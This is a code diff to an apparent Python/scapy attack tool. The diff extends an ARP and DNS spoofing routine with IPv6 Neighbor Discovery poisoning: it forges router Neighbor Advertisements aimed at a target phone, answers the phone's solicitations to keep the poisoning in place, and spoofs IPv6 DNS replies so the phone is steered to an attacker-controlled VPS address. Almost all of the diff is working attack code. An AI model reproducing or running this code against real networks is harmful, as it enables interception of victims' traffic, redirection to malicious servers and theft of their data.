@@ -25,6 +25,10 @@ def _load():
             DNS,
             DNSRR,
             IP,
+            IPv6,
+            ICMPv6ND_NA,
+            ICMPv6ND_NS,
+            ICMPv6NDOptDstLLAddr,
             TCP,
             UDP,
             AsyncSniffer,
@@ -44,6 +48,10 @@ def _load():
         "DNS": DNS,
         "DNSRR": DNSRR,
         "IP": IP,
+        "IPv6": IPv6,
+        "ICMPv6ND_NA": ICMPv6ND_NA,
+        "ICMPv6ND_NS": ICMPv6ND_NS,
+        "ICMPv6NDOptDstLLAddr": ICMPv6NDOptDstLLAddr,
         "TCP": TCP,
         "UDP": UDP,
         "AsyncSniffer": AsyncSniffer,
@@ -68,6 +76,16 @@ def resolve_mac(iface: str, ip: str, timeout_s: float = 3.0) -> str:
     for _, received in answer:
         return str(received.hwsrc).lower()
     raise WorkerError(f"could not resolve MAC for {ip} on {iface}; is it online?")
+
+
+def mac_to_link_local(mac: str) -> str:
+    """Derive the EUI-64 link-local IPv6 address from a MAC address."""
+    raw = bytes.fromhex(mac.replace(":", "").replace("-", ""))
+    if len(raw) != 6:
+        raise ValueError(f"invalid MAC: {mac!r}")
+    first = raw[0] ^ 0x02
+    eui = bytes([first]) + raw[1:3] + b"\xff\xfe" + raw[3:]
+    return str(ipaddress.IPv6Address(int.from_bytes(b"\xfe\x80" + b"\x00" * 6 + eui, "big")))
 
 
 def arp_restore(
@@ -176,9 +194,16 @@ def run_arp_dns_attack(
     scapy["conf"].verb = 0
     attacker_mac = str(scapy["get_if_hwaddr"](params.iface)).lower()
     gateway_mac = resolve_mac(params.iface, params.gateway_ip)
+    router_ll = ""
+    if gateway_mac:
+        try:
+            router_ll = mac_to_link_local(gateway_mac)
+        except ValueError:
+            router_ll = ""
 
     target_macs: dict[str, str] = {}
     poisons: dict[str, list[object]] = {}
+    ndp_poisons: dict[str, object] = {}
     # Targets that were offline/sleeping at startup (a phone in airplane mode,
     # for example) are kept pending and retried instead of being dropped for
     # the whole attack. Re-discovering it later must not require a restart.
@@ -228,6 +253,20 @@ def run_arp_dns_attack(
                 **arp_fields,
             ),
         ]
+        # IPv6 NDP poison for the phone's default router link-local address:
+        # makes the phone send IPv6 DNS queries to Kali's MAC instead of the
+        # router's MAC, so the IPv6 DNS spoofer below can answer them.
+        if router_ll:
+            try:
+                target_ll = mac_to_link_local(mac)
+                ndp_poisons[ip] = (
+                    scapy["Ether"](src=attacker_mac, dst=mac)
+                    / scapy["IPv6"](src=router_ll, dst=target_ll, hlim=255)
+                    / scapy["ICMPv6ND_NA"](tgt=router_ll, R=0, S=0, O=1)
+                    / scapy["ICMPv6NDOptDstLLAddr"](lladdr=attacker_mac)
+                )
+            except ValueError:
+                ndp_poisons.pop(ip, None)
         return True
 
     for target_ip, target_mac in params.targets:
@@ -258,6 +297,94 @@ def run_arp_dns_attack(
             flush=True,
         )
     all_target_ips = sorted({ip for ip, _ in params.targets})
+
+    ipv6_dns_spoofed = 0
+
+    def handle_ipv6(packet) -> None:
+        nonlocal ipv6_dns_spoofed
+        ether = packet.getlayer(scapy["Ether"])
+        if ether is None:
+            return
+        src_mac = str(ether.src).lower()
+        if src_mac not in target_macs.values():
+            return
+        # Answer phone Neighbor Solicitations for the router link-local with
+        # our MAC, so IPv6 NDP stays poisoned even after router replies.
+        if router_ll and packet.haslayer(scapy["ICMPv6ND_NS"]):
+            ns = packet[scapy["ICMPv6ND_NS"]]
+            if str(ns.tgt).lower() == router_ll.lower():
+                na = (
+                    scapy["Ether"](src=attacker_mac, dst=src_mac)
+                    / scapy["IPv6"](
+                        src=router_ll,
+                        dst=packet[scapy["IPv6"]].src,
+                        hlim=255,
+                    )
+                    / scapy["ICMPv6ND_NA"](tgt=router_ll, R=0, S=1, O=1)
+                    / scapy["ICMPv6NDOptDstLLAddr"](lladdr=attacker_mac)
+                )
+                try:
+                    scapy["sendp"](na, iface=params.iface, verbose=False)
+                except Exception:  # noqa: BLE001
+                    pass
+            return
+        if not (
+            packet.haslayer(scapy["UDP"])
+            and packet.haslayer(scapy["DNS"])
+        ):
+            return
+        udp = packet[scapy["UDP"]]
+        if int(udp.dport) != 53:
+            return
+        dns = packet[scapy["DNS"]]
+        if dns.qr != 0 or dns.qd is None:
+            return
+        qname = dns.qd.qname.decode("utf-8", "replace").rstrip(".").lower()
+        if qname != domain:
+            return  # non-target IPv6 DNS: leave unanswered; phone falls back to IPv4 DNS
+        qtype = int(getattr(dns.qd, "qtype", 1) or 1)
+        # Force AAAA NODATA so the phone uses the IPv4 attacker address.
+        answer = select_dns_answer(qtype, params.vps_ip, "")
+        if answer is None:
+            return
+        kind, value = answer
+        if kind == "NODATA":
+            dns_layer = scapy["DNS"](
+                id=dns.id, qr=1, aa=1, rcode=0, qd=dns.qd
+            )
+        else:
+            dns_layer = scapy["DNS"](
+                id=dns.id,
+                qr=1,
+                aa=1,
+                qd=dns.qd,
+                an=scapy["DNSRR"](
+                    rrname=dns.qd.qname,
+                    type=kind,
+                    ttl=60,
+                    rdata=value,
+                ),
+            )
+        reply = (
+            scapy["Ether"](src=attacker_mac, dst=src_mac)
+            / scapy["IPv6"](
+                src=packet[scapy["IPv6"]].dst,
+                dst=packet[scapy["IPv6"]].src,
+            )
+            / scapy["UDP"](sport=53, dport=udp.sport)
+            / dns_layer
+        )
+        try:
+            scapy["sendp"](reply, iface=params.iface, verbose=False)
+            ipv6_dns_spoofed += 1
+            if ipv6_dns_spoofed <= 5 or ipv6_dns_spoofed % 20 == 0:
+                print(
+                    f"[arp_dns] IPv6 DNS reply {ipv6_dns_spoofed} "
+                    f"for {qname} -> {params.vps_ip}",
+                    flush=True,
+                )
+        except Exception:  # noqa: BLE001
+            pass
 
     def handle(packet) -> None:
         if stop_event.is_set():
@@ -294,6 +421,9 @@ def run_arp_dns_attack(
                         )
                     )
                     scapy["sendp"](forged, iface=params.iface, verbose=False)
+            return
+        if packet.haslayer(scapy["IPv6"]):
+            handle_ipv6(packet)
             return
         if packet.haslayer(scapy["IP"]):
             src_ip = str(packet[scapy["IP"]].src)
@@ -380,7 +510,7 @@ def run_arp_dns_attack(
             )
         else:
             filter_parts.append(f"src host {params.attacker_ip}")
-    filter_parts.extend(["udp port 53", "arp"])
+    filter_parts.extend(["udp port 53", "arp", "ip6"])
     sniffer = scapy["AsyncSniffer"](
         iface=params.iface,
         filter=" or ".join(filter_parts),
@@ -398,6 +528,8 @@ def run_arp_dns_attack(
                 for packets in list(poisons.values()):
                     for poison in packets:
                         scapy["sendp"](poison, iface=params.iface, verbose=False)
+                for ndp_poison in list(ndp_poisons.values()):
+                    scapy["sendp"](ndp_poison, iface=params.iface, verbose=False)
                 last_send = now
                 heartbeat()
             if pending and now - last_pending_check >= params.pending_recheck_interval_s:
@@ -430,6 +562,7 @@ def run_arp_dns_attack(
                     except WorkerError as exc:
                         target_macs.pop(target_ip, None)
                         poisons.pop(target_ip, None)
+                        ndp_poisons.pop(target_ip, None)
                         pending[target_ip] = expected_mac
                         print(
                             f"[arp_dns] target {target_ip} unreachable on recheck: {exc}; "
